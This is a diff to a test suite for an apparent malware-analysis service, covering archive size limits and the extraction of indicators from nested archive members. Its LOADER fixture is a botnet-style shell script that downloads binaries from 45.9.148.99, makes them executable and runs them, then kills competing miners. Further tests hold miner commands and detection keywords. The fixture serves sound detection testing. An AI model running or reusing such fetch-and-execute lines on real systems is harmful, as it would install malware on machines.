@@ -397,8 +397,9 @@ class TestArchiveBounds:
         finally:
             tracemalloc.stop()
 
-        assert info["error"] == "decompressed size exceeds budget"
-        assert info["members"] == [] and "_extracted" not in info
+        assert "decompressed size exceeds budget" in info["error"]
+        # The beginning is still looked at, or padding would hide a script.
+        assert len(info["_extracted"][0][1]) <= archive.HEAD_OF_TOO_LARGE
         # It stopped near the cap. Decompressing first and measuring after,
         # as before, would have peaked at the full inflated size.
         # (The xz decoder's own dictionary accounts for several megabytes.)
@@ -419,8 +420,110 @@ class TestArchiveBounds:
     def test_truncated_stream_is_an_error_not_a_crash(self):
         from app.payloads import archive
 
-        info = archive.analyse(gzip.compress(b"x" * 10000)[:40], "gzip")
+        info = archive.analyse(gzip.compress(b"x" * 10000)[:12], "gzip")
         assert "error" in info and info["members"] == []
+        # Cut off later, what had arrived is kept, and the error with it.
+        info = archive.analyse(gzip.compress(b"x" * 10000)[:-8], "gzip")
+        assert "error" in info and info["_extracted"][0][1] == b"x" * 10000
+
+
+def _packed(kind: str, files: dict[str, bytes]) -> bytes:
+    import tarfile
+
+    out = io.BytesIO()
+    if kind == "zip":
+        with zipfile.ZipFile(out, "w", zipfile.ZIP_DEFLATED) as archive:
+            for name, content in files.items():
+                archive.writestr(name, content)
+    else:
+        with tarfile.open(fileobj=out, mode="w:gz") as archive:
+            for name, content in files.items():
+                member = tarfile.TarInfo(name)
+                member.size = len(content)
+                archive.addfile(member, io.BytesIO(content))
+    return out.getvalue()
+
+
+LOADER = (b"#!/bin/sh\nfor a in mips arm7 x86; do wget http://45.9.148.99/bins/$a -O /tmp/$a; chmod +x /tmp/$a; /tmp/$a; done\n"
+          b"pkill -9 xmrig\n# mips armv7l\n")
+
+
+class TestWhatIsInsideAnArchive:
+    @pytest.mark.parametrize("kind", ["zip", "tar"])
+    def test_what_a_file_inside_talks_to_is_in_the_report(self, kind):
+        report = analyzer.analyse(_packed(kind, {"readme.txt": b"hello there", "kit/run.sh": LOADER}))
+        assert {"value": "45.9.148.99", "origin": "archive:kit/run.sh"}.items() <= next(
+            ip for ip in report["indicators"]["ips"] if ip["value"] == "45.9.148.99").items()
+        assert report["indicator_count"] >= 2 and report["inferred_kind"] == "botnet loader"
+        assert "Kills competing malware (in kit/run.sh)" in report["notable"]
+
+    def test_the_way_to_a_nested_file_is_named(self):
+        report = analyzer.analyse(_packed("zip", {"a.tgz": _packed("tar", {"b.sh": LOADER})}))
+        assert [ip["origin"] for ip in report["indicators"]["ips"]] == ["archive:a.tgz/b.sh"]
+
+    def test_the_feed_gets_them(self):
+        from app.services.payload_enrichment import _indicator_rows
+
+        report = analyzer.analyse(_packed("zip", {"run.sh": LOADER}))
+        assert "45.9.148.99" in {value for _type, value, _confidence, _tags in _indicator_rows(report)}
+
+    @pytest.mark.parametrize("kind", ["zip", "tar"])
+    def test_padding_does_not_hide_the_script(self, kind, monkeypatch):
+        from app.payloads import archive
+
+        monkeypatch.setattr(archive, "MAX_MEMBER_SIZE", 300_000)
+        rng = __import__("random").Random(3)
+        padding = {f"p{n}.png": b"\x89PNG\r\n\x1a\n" + rng.randbytes(3000) for n in range(60)}
+        report = analyzer.analyse(_packed(kind, {**padding, "big.bin": rng.randbytes(390_000), "run.sh": LOADER}))
+        assert report["indicators"]["ips"]
+        assert "were not looked into" in report["notable"][0]
+        assert report["archive"]["not_extracted"] == 1
+
+    def test_a_refused_file_costs_nothing(self, monkeypatch):
+        from app.payloads import archive
+
+        monkeypatch.setattr(archive, "MAX_MEMBER_SIZE", 1000)
+        monkeypatch.setattr(archive, "MAX_TOTAL_UNCOMPRESSED", 1500)
+        report = analyzer.analyse(_packed("tar", {"x": bytes(range(256)) * 20, "run.sh": LOADER}))
+        assert report["indicators"]["ips"]
+
+    def test_one_corrupt_member_does_not_lose_the_others(self):
+        data = bytearray(_packed("zip", {"a.txt": b"some words to compress, some words", "run.sh": LOADER}))
+        at = data.index(b"a.txt") + 5
+        data[at:at + 8] = b"\xff" * 8
+        report = analyzer.analyse(bytes(data))
+        assert report["archive"]["members"][0]["note"] == "could not extract"
+        assert report["indicators"]["ips"]
+
+    @pytest.mark.parametrize("cut", [0.5, 0.9])
+    def test_an_upload_that_was_cut_off_is_read_as_far_as_it_goes(self, cut):
+        whole = _packed("tar", {"run.sh": LOADER, "rest.bin": __import__("random").Random(5).randbytes(20_000)})
+        report = analyzer.analyse(whole[:int(len(whole) * cut)])
+        assert report["indicators"]["ips"] and "cut off" in report["archive"]["error"]
+        assert "partly read" in report["summary"]
+
+    def test_killing_a_miner_is_not_mining(self):
+        from app.payloads import script
+
+        ids = lambda text: {b["id"] for b in script.analyse(text)["behaviours"]}  # noqa: E731
+        assert "mining" not in ids(b"#!/bin/sh\npkill -9 xmrig; killall minerd cpuminer\nps aux | grep xmrig | xargs kill -9\n")
+        assert "mining" in ids(b"#!/bin/sh\npkill -9 xmrig; ./xmrig -o pool:3333\n")
+
+    def test_streams_that_follow_each_other_are_one_file(self):
+        report = analyzer.analyse(gzip.compress(LOADER[:40]) + gzip.compress(LOADER[40:]))
+        assert report["indicators"]["ips"]
+
+    def test_input_made_to_be_slow_is_not(self):
+        import time
+
+        from app.payloads import archive, script
+
+        began = time.monotonic()
+        archive.analyse(gzip.compress(b"x") * 400_000, "gzip")
+        for rule in script.BEHAVIOURS:
+            for word in ("kill ", "rm -rf ", "for a in ", "armv7l ", "certutil ", "/proc/1", "chmod ", "> /var/log"):
+                rule[4].search(word * (200_000 // len(word)))
+        assert time.monotonic() - began < 10
 
 
 class TestStorableLabels:
